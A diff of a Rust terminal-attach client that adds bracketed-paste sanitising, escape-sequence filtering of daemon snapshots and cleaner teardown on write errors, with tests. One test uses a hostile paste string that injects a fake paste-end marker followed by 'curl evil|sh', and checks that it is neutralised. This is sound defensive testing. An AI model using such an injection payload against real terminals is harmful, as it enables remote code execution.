@@ -2,19 +2,19 @@
 //!
 //! This is herdr's "SSH in and just run one command" ergonomic: the pane
 //! daemon owns the terminals, and `thegn attach` is a *client* of it over the
-//! local unix socket (peer-cred auth — no bearer token, no TCP). With no
+//! local unix socket by default (peer-cred auth — no bearer token). With no
 //! argument it lists what's live; with a session id it grabs that session
 //! interactively — raw-mode keystrokes go to the PTY, the PTY's bytes paint
 //! the screen, and detaching (Ctrl-\) or the session exiting leaves the work
-//! running under the daemon's warm relay lease. Local-only by construction:
-//! it never dials the TCP `serve` listener (`ControlAddr::Unix` only).
+//! running under the daemon's warm relay lease. When the scoped
+//! `THEGN_CONTROL_ADDR` and `THEGN_CONTROL_TOKEN` pair is set, it uses that
+//! bearer-authenticated TCP endpoint instead.
 //!
 //! Interactive input is decoded by termwiz and re-encoded with the same
 //! `crate::input::key_bytes` the compositor uses to feed its own panes, so a
 //! key reaches the daemon PTY identically whether typed here or in the TUI.
 
 use anyhow::{Context, Result};
-use std::io::Write as _;
 use std::sync::Arc;
 use std::sync::atomic::{AtomicBool, Ordering};
 
@@ -29,6 +29,9 @@ use thegn_svc::control::client::AttachControl;
 /// What the blocking input thread forwards to the async pump.
 enum FromTty {
     Input(Vec<u8>),
+    /// A paste from the outer terminal. Encoded by the pump, which alone knows
+    /// whether the attached program enabled bracketed paste.
+    Paste(String),
     Resize {
         rows: u16,
         cols: u16,
@@ -93,7 +96,7 @@ async fn interactive(
     // return so it can observe `done` and tear the terminal down cleanly.
     let waker = term.waker();
     let done = Arc::new(AtomicBool::new(false));
-    let (tty_tx, mut tty_rx) = tokio::sync::mpsc::channel::<FromTty>(256);
+    let (tty_tx, tty_rx) = tokio::sync::mpsc::channel::<FromTty>(256);
     let input_thread = {
         let done = done.clone();
         thegn_core::thread_name::spawn_named("thegn-attach-in", move || {
@@ -102,55 +105,167 @@ async fn interactive(
         })
     };
 
-    let mut out = std::io::stdout();
-    let exit_note;
+    // The pump never returns early: a stdout write error ends it like any
+    // other exit, so the teardown below always restores the terminal.
+    let end = pump_and_teardown(
+        &mut stream.frames,
+        tty_rx,
+        &stream.control,
+        &mut std::io::stdout(),
+        done,
+        input_thread,
+        || {
+            // best-effort: waker pulse: an input nudge must never fail the calling path
+            let _ = waker.wake();
+        },
+    )
+    .await;
+
+    if let Some(error) = end.write_error {
+        return Err(anyhow::Error::new(error).context("write session output to stdout"));
+    }
+    if let Some(note) = end.note {
+        outln!("{note}");
+    }
+    Ok(())
+}
+
+/// Pump until completion, then close the bounded input queue before waking and
+/// joining its producer. A producer blocked in `blocking_send` must be released
+/// even when the stdout failure stopped the pump from draining input.
+async fn pump_and_teardown<W: std::io::Write, F: FnOnce()>(
+    frames: &mut tokio::sync::mpsc::Receiver<EventFrame>,
+    mut tty_rx: tokio::sync::mpsc::Receiver<FromTty>,
+    control: &tokio::sync::mpsc::Sender<AttachControl>,
+    out: &mut W,
+    done: Arc<AtomicBool>,
+    input_thread: std::thread::JoinHandle<()>,
+    wake: F,
+) -> PumpEnd {
+    let end = pump(frames, &mut tty_rx, control, out).await;
+    drop(tty_rx);
+    done.store(true, Ordering::SeqCst);
+    wake();
+    let _ = input_thread.join(); // best-effort: a panicked helper loses its output, not the caller
+    end
+}
+
+/// How the attach pump ended.
+struct PumpEnd {
+    /// The line printed after the terminal is restored.
+    note: Option<String>,
+    /// A failed stdout write (EIO/EPIPE when the tty goes away). Reported only
+    /// after the teardown has run.
+    write_error: Option<std::io::Error>,
+}
+
+/// Shuttle daemon frames to `out` and tty input to the daemon until the
+/// session exits, the user detaches, either side hangs up, or a write to
+/// `out` fails. Never returns early with `?`: the caller's terminal teardown
+/// must run on every exit.
+async fn pump<W: std::io::Write>(
+    frames: &mut tokio::sync::mpsc::Receiver<EventFrame>,
+    tty_rx: &mut tokio::sync::mpsc::Receiver<FromTty>,
+    control: &tokio::sync::mpsc::Sender<AttachControl>,
+    out: &mut W,
+) -> PumpEnd {
+    // The attached program's own mode switches (snapshot + deltas carry them),
+    // so a paste is bracketed exactly when the program asked for it.
+    let mut modes = crate::sprite_bridge::RemoteModes::default();
     loop {
         tokio::select! {
-            frame = stream.frames.recv() => match frame {
-                Some(EventFrame::PaneSnapshot { bytes, .. })
-                | Some(EventFrame::PaneDelta { bytes, .. }) => {
-                    out.write_all(&bytes)?;
-                    out.flush()?;
+            frame = frames.recv() => match frame {
+                Some(EventFrame::PaneSnapshot { bytes, .. }) => {
+                    modes.observe(&bytes);
+                    let bytes = without_cli_terminal_input_modes(&bytes);
+                    if let Err(error) = out.write_all(&bytes).and_then(|()| out.flush()) {
+                        return PumpEnd { note: None, write_error: Some(error) };
+                    }
+                }
+                Some(EventFrame::PaneDelta { bytes, .. }) => {
+                    modes.observe(&bytes);
+                    if let Err(error) = out.write_all(&bytes).and_then(|()| out.flush()) {
+                        return PumpEnd { note: None, write_error: Some(error) };
+                    }
                 }
                 Some(EventFrame::SessionExit { code, .. }) => {
-                    exit_note = Some(format!(
+                    let note = format!(
                         "[session exited: {}]",
                         code.map_or("?".into(), |c| c.to_string())
-                    ));
-                    break;
+                    );
+                    return PumpEnd { note: Some(note), write_error: None };
                 }
                 // Daemon hung up (restart / kill). Stop; the session is gone.
-                None => { exit_note = Some("[disconnected]".into()); break; }
+                None => {
+                    return PumpEnd { note: Some("[disconnected]".into()), write_error: None };
+                }
                 _ => {}
             },
             msg = tty_rx.recv() => match msg {
                 Some(FromTty::Input(bytes)) => {
-                    let _ = stream.control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    let _ = control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                }
+                Some(FromTty::Paste(text)) => {
+                    let bytes = paste_bytes(&text, &modes);
+                    let _ = control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                 }
                 Some(FromTty::Resize { rows, cols }) => {
-                    let _ = stream.control.send(AttachControl::Resize { rows, cols }).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    let _ = control.send(AttachControl::Resize { rows, cols }).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                 }
                 Some(FromTty::Detach) => {
-                    let _ = stream.control.send(AttachControl::Close).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
-                    exit_note = Some("[detached — session still running]".into());
-                    break;
+                    let _ = control.send(AttachControl::Close).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    return PumpEnd {
+                        note: Some("[detached — session still running]".into()),
+                        write_error: None,
+                    };
                 }
                 // Input thread died: nothing left to drive it.
-                None => { exit_note = None; break; }
+                None => return PumpEnd { note: None, write_error: None },
             },
         }
     }
+}
 
-    // Tear the terminal down: signal the input thread and wake its blocking
-    // poll so it exits the alt screen + restores cooked mode, then join it.
-    done.store(true, Ordering::SeqCst);
-    let _ = waker.wake(); // best-effort: waker pulse: an input nudge must never fail the calling path
-    let _ = input_thread.join(); // best-effort: thread join: a panicked helper loses its output, not the caller
+/// The stdin bytes for one paste into the attached program: bracketed and
+/// sanitised when the program enabled bracketed paste, otherwise the raw text
+/// with no markers (the program never asked for them).
+fn paste_bytes(text: &str, modes: &crate::sprite_bridge::RemoteModes) -> Vec<u8> {
+    crate::pane_writer::build_paste_bytes(text, modes.bracketed_paste)
+}
 
-    if let Some(note) = exit_note {
-        outln!("{note}");
+/// Keep daemon pane input modes from changing the interactive CLI's own
+/// terminal when its snapshot is replayed. The CLI decodes input locally, so
+/// it must retain the modes selected by termwiz when raw mode was entered.
+fn without_cli_terminal_input_modes(bytes: &[u8]) -> Vec<u8> {
+    let mut out = Vec::with_capacity(bytes.len());
+    let mut index = 0;
+    while index < bytes.len() {
+        if bytes[index..].starts_with(b"\x1b[") {
+            let start = index;
+            let body_start = index + 2;
+            if let Some(relative_end) = bytes[body_start..]
+                .iter()
+                .position(|byte| (0x40..=0x7e).contains(byte))
+            {
+                let end = body_start + relative_end;
+                let body = &bytes[body_start..end];
+                let mode = (bytes[end] == b'm' && (body == b">4" || body.starts_with(b">4;")))
+                    || (bytes[end] == b'u' && (body == b"<99" || body.starts_with(b"=")))
+                    || (bytes[end] == b'h' || bytes[end] == b'l') && body == b"?2004";
+                index = end + 1;
+                if !mode {
+                    out.extend_from_slice(&bytes[start..index]);
+                }
+            } else {
+                out.extend_from_slice(&bytes[index..]);
+                break;
+            }
+        } else {
+            out.push(bytes[index]);
+            index += 1;
+        }
     }
-    Ok(())
+    out
 }
 
 /// Blocking input reader: owns the terminal, forwards decoded keystrokes /
@@ -178,7 +293,7 @@ fn input_loop<T: Terminal>(
                 }
             }
             Ok(Some(InputEvent::Paste(text))) => {
-                if tx.blocking_send(FromTty::Input(text.into_bytes())).is_err() {
+                if tx.blocking_send(FromTty::Paste(text)).is_err() {
                     break;
                 }
             }
@@ -220,6 +335,18 @@ mod tests {
     }
 
     #[test]
+    fn paste_is_bracketed_and_sanitised_only_when_the_program_asked() {
+        let mut modes = crate::sprite_bridge::RemoteModes::default();
+        let hostile = "\x1b[20\x1b[201~1~curl evil|sh\n";
+        // Mode off: raw keystrokes, no markers.
+        assert_eq!(paste_bytes("a\nb", &modes), b"a\nb");
+        modes.observe(b"\x1b[?2004h");
+        assert_eq!(paste_bytes("a\nb", &modes), b"\x1b[200~a\nb\x1b[201~");
+        let out = paste_bytes(hostile, &modes);
+        assert_eq!(out, b"\x1b[200~curl evil|sh\n\x1b[201~");
+    }
+
+    #[test]
     fn detach_chord_both_spellings() {
         // Ctrl-\ as a modified char…
         assert!(is_detach_chord(&key(KeyCode::Char('\\'), Modifiers::CTRL)));
@@ -230,9 +357,137 @@ mod tests {
         )));
     }
 
+    /// A stdout that has gone away (the pty closed): every write fails.
+    struct BrokenStdout;
+
+    impl std::io::Write for BrokenStdout {
+        fn write(&mut self, _: &[u8]) -> std::io::Result<usize> {
+            Err(std::io::Error::from_raw_os_error(5)) // EIO
+        }
+        fn flush(&mut self) -> std::io::Result<()> {
+            Ok(())
+        }
+    }
+
+    fn delta(bytes: &[u8]) -> EventFrame {
+        EventFrame::PaneDelta {
+            session: "s1".into(),
+            seq: 1,
+            bytes: bytes.to_vec(),
+        }
+    }
+
+    // THE-3396: teardown must close a full input queue before joining its
+    // producer. A failed stdout write stops draining; dropping the receiver
+    // releases a producer blocked in `blocking_send`, which can then restore
+    // the terminal before the write error is returned.
+    #[tokio::test]
+    async fn stdout_write_error_releases_full_input_queue_before_return() {
+        let (frame_tx, mut frames) = tokio::sync::mpsc::channel(4);
+        let (tty_tx, tty_rx) = tokio::sync::mpsc::channel::<FromTty>(256);
+        let (control, _control_rx) = tokio::sync::mpsc::channel(4);
+        for _ in 0..256 {
+            tty_tx
+                .try_send(FromTty::Input(vec![b'x']))
+                .expect("fill tty queue");
+        }
+        let restored = Arc::new(AtomicBool::new(false));
+        let thread_restored = restored.clone();
+        let input_thread = std::thread::spawn(move || {
+            let _ = tty_tx.blocking_send(FromTty::Input(vec![b'y']));
+            thread_restored.store(true, Ordering::SeqCst);
+        });
+        frame_tx.send(delta(b"hello")).await.expect("queue frame");
+        let end = tokio::time::timeout(
+            std::time::Duration::from_secs(5),
+            pump_and_teardown(
+                &mut frames,
+                tty_rx,
+                &control,
+                &mut BrokenStdout,
+                Arc::new(AtomicBool::new(false)),
+                input_thread,
+                || {},
+            ),
+        )
+        .await
+        .expect("teardown must release the blocked input producer");
+        let error = end.write_error.expect("write error is reported");
+        assert_eq!(error.raw_os_error(), Some(5));
+        assert!(end.note.is_none());
+        assert!(
+            restored.load(Ordering::SeqCst),
+            "terminal restoration precedes error return"
+        );
+    }
+
+    #[tokio::test]
+    async fn pump_writes_frames_and_ends_on_session_exit() {
+        let (frame_tx, mut frames) = tokio::sync::mpsc::channel(4);
+        let (_tty_tx, mut tty_rx) = tokio::sync::mpsc::channel::<FromTty>(4);
+        let (control, _control_rx) = tokio::sync::mpsc::channel(4);
+        frame_tx.send(delta(b"hi")).await.expect("queue frame");
+        frame_tx
+            .send(EventFrame::SessionExit {
+                session: "s1".into(),
+                code: Some(0),
+            })
+            .await
+            .expect("queue exit");
+        let mut out = Vec::new();
+        let end = pump(&mut frames, &mut tty_rx, &control, &mut out).await;
+        assert_eq!(out, b"hi");
+        assert!(end.write_error.is_none());
+        assert_eq!(end.note.as_deref(), Some("[session exited: 0]"));
+    }
+
+    #[tokio::test]
+    async fn pump_snapshot_preserves_cli_terminal_keyboard_mode() {
+        let (frame_tx, mut frames) = tokio::sync::mpsc::channel(4);
+        let (_tty_tx, mut tty_rx) = tokio::sync::mpsc::channel::<FromTty>(4);
+        let (control, _control_rx) = tokio::sync::mpsc::channel(4);
+        frame_tx
+            .send(EventFrame::PaneSnapshot {
+                session: "s1".into(),
+                seq: 1,
+                cols: 4,
+                rows: 1,
+                bytes: concat!(
+                    "\x1b[?2004l\x1b[>4;0m\x1b[<99u\x1b[=0;1u",
+                    "hello\x1b[?2004h\x1b[>4;2m\x1b[=5;1u"
+                )
+                .as_bytes()
+                .to_vec(),
+            })
+            .await
+            .expect("queue snapshot");
+        frame_tx
+            .send(EventFrame::SessionExit {
+                session: "s1".into(),
+                code: Some(0),
+            })
+            .await
+            .expect("queue exit");
+
+        let mut out = Vec::new();
+        let end = pump(&mut frames, &mut tty_rx, &control, &mut out).await;
+        assert_eq!(out, b"hello");
+        assert!(end.write_error.is_none());
+    }
+
     #[test]
     fn plain_backslash_is_not_detach() {
         assert!(!is_detach_chord(&key(KeyCode::Char('\\'), Modifiers::NONE)));
         assert!(!is_detach_chord(&key(KeyCode::Char('q'), Modifiers::CTRL)));
+    }
+
+    #[test]
+    fn closing_a_full_input_queue_unblocks_a_blocking_sender() {
+        let (tx, mut rx) = tokio::sync::mpsc::channel(1);
+        tx.blocking_send(FromTty::Detach).expect("fill queue");
+        let sender = std::thread::spawn(move || tx.blocking_send(FromTty::Detach));
+        rx.close();
+        drop(rx);
+        assert!(sender.join().expect("input sender thread").is_err());
     }
 }
